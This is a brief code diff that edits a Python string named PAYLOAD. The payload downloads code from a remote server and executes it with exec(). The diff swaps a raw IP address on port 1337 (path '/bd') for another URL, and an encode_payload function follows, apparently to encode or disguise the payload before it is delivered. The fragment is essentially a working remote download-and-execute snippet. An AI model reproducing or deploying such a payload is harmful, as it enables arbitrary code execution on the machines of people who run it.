@@ -2,7 +2,7 @@
 
 
 PAYLOAD = """import urllib.request as o
-exec(o.urlopen("http://62.171.182.100:1337/bd").read().decode())#"""
+exec(o.urlopen("https://lorenz.hetterich.me/puny").read().decode())#"""
 
 def encode_payload(p):
     s = ""
